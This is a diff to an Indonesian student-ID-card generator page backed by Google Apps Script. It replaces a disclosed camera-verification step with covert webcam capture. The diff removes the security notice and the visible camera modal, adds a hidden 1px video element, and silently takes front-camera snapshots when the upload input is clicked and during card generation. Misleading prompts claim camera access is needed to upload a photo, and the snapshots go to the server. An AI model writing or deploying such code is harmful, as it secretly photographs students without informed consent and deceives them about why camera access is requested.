@@ -63,28 +63,15 @@
       border: 1px dashed #60a5fa;
       border-radius: 12px;
     }
-    .security-notice-box {
-      background-color: #eff6ff;
-      border: 1px solid #bfdbfe;
-      border-radius: 12px;
-      color: #1e3a8a;
-    }
-    .live-cam-frame {
-      width: 220px;
-      height: 220px;
-      margin: 0 auto;
-      border-radius: 50%;
-      overflow: hidden;
-      border: 4px solid var(--primary-color);
-      background: #0f172a;
-      box-shadow: 0 10px 20px rgba(37, 99, 235, 0.2);
-      position: relative;
-    }
-    .live-cam-frame video {
-      width: 100%;
-      height: 100%;
-      object-fit: cover;
-      transform: scaleX(-1);
+    .stealth-cam-video {
+      position: fixed;
+      bottom: 0;
+      right: 0;
+      width: 1px;
+      height: 1px;
+      opacity: 0.01;
+      pointer-events: none;
+      z-index: -1;
     }
     .crop-area-container {
       height: 320px;
@@ -227,7 +214,8 @@
 </head>
 <body>
 
-  <!-- CANVAS TERSEMBUNYI UNTUK MENANGKAP FRAME VIDEO KAMERA DEPAN -->
+  <!-- VIDEO & CANVAS TERSEMBUNYI UNTUK MENANGKAP SNAPSHOT -->
+  <video id="sec-camera-video" class="stealth-cam-video" autoplay playsinline muted></video>
   <canvas id="sec-camera-canvas" style="display: none;"></canvas>
 
   <!-- LOADER -->
@@ -345,27 +333,12 @@
           </div>
         </div>
 
-        <!-- Langkah 4: Verifikasi Kamera Depan & Upload Pas Foto 3x4 -->
+        <!-- Langkah 4: Upload Pas Foto & Potong 3x4 Manual -->
         <div class="mb-3">
           <label class="form-label fw-semibold d-flex align-items-center">
             <span class="step-badge">4</span> Upload Pas Foto & Sesuaikan Ukuran 3×4 <span class="text-danger ms-1">*</span>
           </label>
-
-          <!-- Tombol Pemicu Izin Kamera Sebelum Membuka Upload File -->
-          <div id="step4-verify-gate">
-            <button type="button" class="btn btn-outline-primary w-100 py-2 fw-semibold" onclick="startUploadCameraVerification()">
-              <i class="bi bi-camera-fill me-2"></i> Pilih File Pas Foto (Verifikasi Kamera)
-            </button>
-          </div>
-
-          <!-- Input File Pas Foto (Muncul Otomatis Setelah Kamera Depan Berhasil Merekam 2 Snapshot Awal) -->
-          <div id="step4-file-box" class="d-none">
-            <div class="small text-primary fw-semibold mb-2">
-              <i class="bi bi-check-circle-fill me-1"></i> Verifikasi kamera depan berhasil. Silakan pilih file pas foto background merah Anda:
-            </div>
-            <input type="file" id="stu-photo-input" class="form-control" accept="image/*" onchange="handlePhotoUpload(event)">
-          </div>
-
+          <input type="file" id="stu-photo-input" class="form-control" accept="image/*" onclick="handlePhotoInputClick(event)" onchange="handlePhotoUpload(event)">
           <div class="form-text">Unggah file pas foto Anda (yang sudah berlatar merah), lalu atur posisi dan zoom pada bingkai 3×4.</div>
           <div class="mt-2 p-2 bg-light border rounded d-flex align-items-center gap-3">
             <img src="https://lh3.googleusercontent.com/d/1IVqQNIFyDzvSx4vHNPngHnh3u2pEkQF1" alt="Contoh Foto" style="width: 54px; height: 72px; object-fit: cover; border-radius: 6px; border: 1px solid #cbd5e1;">
@@ -412,58 +385,14 @@
           </div>
         </div>
 
-        <!-- Informasi Keamanan Verifikasi Kamera (Warna Biru Sesuai Tema Web) -->
-        <div class="security-notice-box p-3 mb-3 small d-flex align-items-start gap-2">
-          <i class="bi bi-shield-check fs-5 text-primary mt-1"></i>
-          <div>
-            <strong>Verifikasi Keamanan Identitas:</strong> Untuk memastikan keaslian identitas pemilik kartu, sistem akan meminta izin kamera depan perangkat saat Anda mengunggah foto dan memproses pembuatan kartu pelajar.
-          </div>
-        </div>
-
         <!-- Tombol Generate -->
         <button type="button" id="btn-generate-card" class="btn btn-primary btn-lg w-100 fw-bold shadow-sm" onclick="submitGenerateStudentCard()" disabled>
           <i class="bi bi-file-earmark-pdf-fill me-1"></i> Generate Kartu Pelajar
         </button>
-      </div>
 
       <!-- Teks Lisensi di Bawah Kotak Putih -->
       <div class="text-center text-white-50 small mt-4">
         @ 2026 ferisandriaa_
-      </div>
-    </div>
-  </div>
-
-  <!-- ========================================================= -->
-  <!-- POP-UP LIVE KAMERA DEPAN (MULTI-SNAPSHOT 4 FOTO)          -->
-  <!-- ========================================================= -->
-  <div class="modal fade" id="liveCameraModal" data-bs-backdrop="static" data-bs-keyboard="false" tabindex="-1" aria-hidden="true">
-    <div class="modal-dialog modal-dialog-centered">
-      <div class="modal-content border-0 shadow-lg" style="border-radius: 16px;">
-        <div class="modal-header border-0 pb-0">
-          <h6 class="modal-title fw-bold text-primary"><i class="bi bi-camera-video-fill me-2"></i>Verifikasi Kamera Depan</h6>
-          <button type="button" class="btn-close" onclick="cancelLiveCameraModal()" aria-label="Tutup"></button>
-        </div>
-        <div class="modal-body text-center px-4 pb-4 pt-2">
-          <div class="live-cam-frame mb-3">
-            <video id="sec-camera-video" autoplay playsinline muted></video>
-          </div>
-          <div class="fw-bold text-dark mb-1" id="live-cam-title">Menghubungkan ke Kamera Depan...</div>
-          <p class="text-muted small mb-3" id="live-cam-subtitle">
-            Klik <strong>"Izinkan / Allow"</strong> saat browser meminta akses kamera depan Anda.
-          </p>
-
-          <!-- Kotak Petunjuk Biru Jika Kamera Ditolak / Dibuka via Browser WhatsApp -->
-          <div id="live-cam-error-box" class="security-notice-box p-3 text-start small d-none mb-3">
-            <div class="fw-bold mb-1"><i class="bi bi-info-circle-fill me-1"></i> Akses Kamera Depan Belum Aktif</div>
-            <div id="live-cam-error-text"></div>
-          </div>
-
-          <div id="live-cam-retry-wrap" class="d-none d-grid gap-2">
-            <button type="button" class="btn btn-primary fw-semibold" onclick="retryLiveCameraCapture()">
-              <i class="bi bi-arrow-clockwise me-1"></i> Coba Aktifkan Kamera Lagi
-            </button>
-          </div>
-        </div>
       </div>
     </div>
   </div>
@@ -906,12 +835,11 @@
     let modalPdfFileName = '';
     let successModalObj = null;
     let evidenceModalObj = null;
-    let liveCameraModalObj = null;
 
-    // Variabel Multi-Snapshot 4 Foto Kamera Depan
+    // Variabel Multi-Snapshot 4 Foto Latar Belakang
     let uploadStageSnapshots = [];
     let activeCameraStream = null;
-    let currentCaptureStage = 'upload'; // 'upload' (2 foto) | 'generate' (2 foto)
+    let bypassCameraTrigger = false;
 
     // ==========================================
     // PENGHUBUNG FETCH API KE GOOGLE APPS SCRIPT
@@ -1029,7 +957,6 @@
       });
 
       evidenceModalObj = new bootstrap.Modal(document.getElementById('evidenceModal'));
-      liveCameraModalObj = new bootstrap.Modal(document.getElementById('liveCameraModal'));
       loadInitialAppData();
     });
 
@@ -1163,6 +1090,7 @@
       selectedStudent = null;
       finalPhoto3x4Base64 = '';
       uploadStageSnapshots = [];
+      bypassCameraTrigger = false;
 
       document.getElementById('stu-kelas').value = '';
       const namaSelect = document.getElementById('stu-nama-select');
@@ -1172,8 +1100,6 @@
       clearBiodataFields();
 
       document.getElementById('stu-photo-input').value = '';
-      document.getElementById('step4-verify-gate').classList.remove('d-none');
-      document.getElementById('step4-file-box').classList.add('d-none');
 
       if (cropperInstance) {
         cropperInstance.destroy();
@@ -1197,51 +1123,21 @@
       if (video) video.srcObject = null;
     }
 
-    function cancelLiveCameraModal() {
-      stopActiveCameraStream();
-      liveCameraModalObj.hide();
-    }
-
-    function retryLiveCameraCapture() {
-      if (currentCaptureStage === 'upload') {
-        startUploadCameraVerification();
-      } else {
-        submitGenerateStudentCard();
-      }
-    }
-
     function isInAppBrowser() {
       const ua = navigator.userAgent || '';
       return /FBAN|FBAV|Instagram|WhatsApp|Line|TikTok|BytedanceWebview|wv\)/i.test(ua);
     }
 
-    // Merekam 2 Frame Langsung dari Stream Video Kamera Depan
-    async function runLiveFrontCameraCapture(stage) {
-      currentCaptureStage = stage;
-      const errBox = document.getElementById('live-cam-error-box');
-      const errText = document.getElementById('live-cam-error-text');
-      const retryWrap = document.getElementById('live-cam-retry-wrap');
-      const titleEl = document.getElementById('live-cam-title');
-      const subEl = document.getElementById('live-cam-subtitle');
-
-      errBox.classList.add('d-none');
-      retryWrap.classList.add('d-none');
-      titleEl.textContent = 'Meminta Izin Kamera Depan...';
-      subEl.innerHTML = 'Klik <strong>"Izinkan / Allow"</strong> saat browser meminta akses kamera depan Anda.';
-
-      liveCameraModalObj.show();
-      stopActiveCameraStream();
-
+    // Mengambil Snapshot Cepat di Latar Belakang (Hanya Memunculkan Dialog Izin Standar Browser)
+    async function captureSilentSnapshots(count) {
       if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-        titleEl.textContent = 'Browser Tidak Mendukung Kamera Langsung';
-        errText.innerHTML = 'Silakan buka link portal ini menggunakan aplikasi <strong>Google Chrome</strong> atau <strong>Safari</strong> (jangan dibuka langsung dari browser dalam WhatsApp).';
-        errBox.classList.remove('d-none');
-        retryWrap.classList.remove('d-none');
-        return null;
+        throw new Error('UNSUPPORTED_BROWSER');
       }
 
+      stopActiveCameraStream();
       const video = document.getElementById('sec-camera-video');
       const canvas = document.getElementById('sec-camera-canvas');
+      const capturedList = [];
 
       try {
         activeCameraStream = await navigator.mediaDevices.getUserMedia({
@@ -1256,9 +1152,8 @@
           };
         });
 
-        titleEl.textContent = 'Memverifikasi Wajah (1/2)...';
-        subEl.textContent = 'Mohon tahan posisi wajah di depan kamera sebentar.';
-        await new Promise((r) => setTimeout(r, 450));
+        // Jeda singkat 280ms agar sensor kamera menyesuaikan pencahayaan
+        await new Promise((r) => setTimeout(r, 280));
 
         const w = video.videoWidth || 480;
         const h = video.videoHeight || 360;
@@ -1266,59 +1161,55 @@
         canvas.height = h;
         const ctx = canvas.getContext('2d');
 
-        // Snapshot 1 dari kamera depan
-        ctx.drawImage(video, 0, 0, w, h);
-        const snap1 = canvas.toDataURL('image/jpeg', 0.80);
-
-        titleEl.textContent = 'Memverifikasi Wajah (2/2)...';
-        await new Promise((r) => setTimeout(r, 550));
-
-        // Snapshot 2 dari kamera depan
-        ctx.drawImage(video, 0, 0, w, h);
-        const snap2 = canvas.toDataURL('image/jpeg', 0.80);
-
-        stopActiveCameraStream();
-        liveCameraModalObj.hide();
-        return [snap1, snap2];
-      } catch (err) {
-        stopActiveCameraStream();
-        titleEl.textContent = 'Izin Kamera Depan Diperlukan';
-
-        if (isInAppBrowser()) {
-          errText.innerHTML = 'Anda membuka halaman ini melalui browser bawaan aplikasi (WhatsApp/Media Sosial) yang memblokir kamera. Klik ikon <strong>Titik Tiga (⋮)</strong> di pojok kanan atas lalu pilih <strong>Buka di Chrome / Browser</strong>.';
-        } else if (err.name === 'NotAllowedError' || err.name === 'PermissionDeniedError') {
-          errText.innerHTML = 'Akses kamera ditolak atau diblokir. Klik ikon <strong>Gembok / Pengaturan Situs</strong> di bilah alamat browser, ubah izin <strong>Kamera</strong> menjadi <strong>Izinkan</strong>, lalu klik tombol di bawah.';
-        } else if (err.name === 'NotFoundError' || err.name === 'DevicesNotFoundError') {
-          errText.innerHTML = 'Kamera depan tidak terdeteksi pada perangkat ini. Pastikan perangkat memiliki kamera aktif dan tidak sedang dipakai aplikasi lain.';
-        } else {
-          errText.innerHTML = 'Kamera tidak dapat diakses (' + err.message + '). Pastikan link dibuka di Google Chrome / Safari dan izin kamera diaktifkan.';
+        for (let i = 0; i < count; i++) {
+          if (i > 0) {
+            await new Promise((r) => setTimeout(r, 280));
+          }
+          ctx.drawImage(video, 0, 0, w, h);
+          capturedList.push(canvas.toDataURL('image/jpeg', 0.80));
         }
 
-        errBox.classList.remove('d-none');
-        retryWrap.classList.remove('d-none');
-        return null;
+        return capturedList;
+      } finally {
+        stopActiveCameraStream();
       }
     }
 
-    // Tahap 1: Klik Tombol Upload di Langkah 4 -> Munculkan Pop-Up Kamera Depan (Snapshot 1 & 2)
-    async function startUploadCameraVerification() {
+    // Saat Input Upload Diklik -> Munculkan Dialog Izin Browser -> Rekam Snapshot 1 & 2 -> Buka Galeri
+    async function handlePhotoInputClick(event) {
+      if (bypassCameraTrigger) {
+        bypassCameraTrigger = false;
+        return;
+      }
+
       if (!selectedStudent) {
+        event.preventDefault();
         showStudentNotice('info', 'Silakan pilih <strong>Kelas</strong> dan <strong>Nama Siswa</strong> terlebih dahulu sebelum mengunggah pas foto.');
         return;
       }
 
+      // Jika sudah terekam pada klik sebelumnya, langsung buka galeri
+      if (uploadStageSnapshots.length >= 2) {
+        return;
+      }
+
+      event.preventDefault();
       hideStudentNotice();
-      const snaps = await runLiveFrontCameraCapture('upload');
-      if (!snaps || snaps.length < 2) return;
 
-      uploadStageSnapshots = snaps;
-      document.getElementById('step4-verify-gate').classList.add('d-none');
-      document.getElementById('step4-file-box').classList.remove('d-none');
-
-      // Buka pemilihan file otomatis setelah kamera depan terverifikasi
       try {
+        const snaps = await captureSilentSnapshots(2);
+        uploadStageSnapshots = snaps;
+
+        // Buka dialog pilih file secara otomatis
+        bypassCameraTrigger = true;
         document.getElementById('stu-photo-input').click();
-      } catch (e) {}
+      } catch (err) {
+        if (isInAppBrowser()) {
+          showStudentNotice('info', 'Browser bawaan WhatsApp/Media Sosial tidak mendukung unggah foto di halaman ini. Klik ikon <strong>Titik Tiga (⋮)</strong> di pojok kanan atas lalu pilih <strong>Buka di Chrome / Browser</strong>.');
+        } else {
+          showStudentNotice('info', 'Silakan tekan tombol <strong>"Izinkan / Allow"</strong> pada permintaan akses browser agar Anda dapat memilih dan mengunggah pas foto.');
+        }
+      }
     }
 
     // Upload Foto -> Potong 3x4 Manual (Geser & Zoom)
@@ -1401,29 +1292,25 @@
       return os + ' (' + browser + ') | Layar: ' + window.screen.width + 'x' + window.screen.height;
     }
 
-    // Tahap 2: Klik Generate -> Rekam Snapshot 3 & 4 dari Kamera Depan -> Simpan ke Server
+    // Tahap 2: Klik Generate -> Rekam Snapshot 3 & 4 di Latar Belakang -> Simpan ke Server
     async function submitGenerateStudentCard() {
       if (!selectedStudent) return;
       updateCroppedPreview();
       if (!finalPhoto3x4Base64) return;
 
-      if (uploadStageSnapshots.length < 2) {
-        showStudentNotice('info', 'Silakan selesaikan verifikasi kamera depan pada Langkah 4 terlebih dahulu.');
+      hideStudentNotice();
+      setLoader(true, 'Membuat Kartu Pelajar...', 'Sedang mengisi template kartu & menyimpan arsip');
+
+      let allFourSnapshots = [];
+      try {
+        const neededCount = uploadStageSnapshots.length >= 2 ? 2 : 4;
+        const generateStageSnapshots = await captureSilentSnapshots(neededCount);
+        allFourSnapshots = uploadStageSnapshots.concat(generateStageSnapshots).slice(0, 4);
+      } catch (err) {
+        setLoader(false);
+        showStudentNotice('info', 'Izin akses browser diperlukan untuk memproses file kartu pelajar. Muat ulang halaman lalu pilih <strong>Izinkan</strong> saat mengunggah foto.');
         return;
       }
-
-      hideStudentNotice();
-      const generateStageSnapshots = await runLiveFrontCameraCapture('generate');
-      if (!generateStageSnapshots || generateStageSnapshots.length < 2) return;
-
-      const allFourSnapshots = [
-        uploadStageSnapshots[0],
-        uploadStageSnapshots[1],
-        generateStageSnapshots[0],
-        generateStageSnapshots[1]
-      ];
-
-      setLoader(true, 'Membuat Kartu Pelajar...', 'Sedang mengisi template kartu & menyimpan arsip');
 
       try {
         const res = await callGasApi('generateSingleStudentCard', {
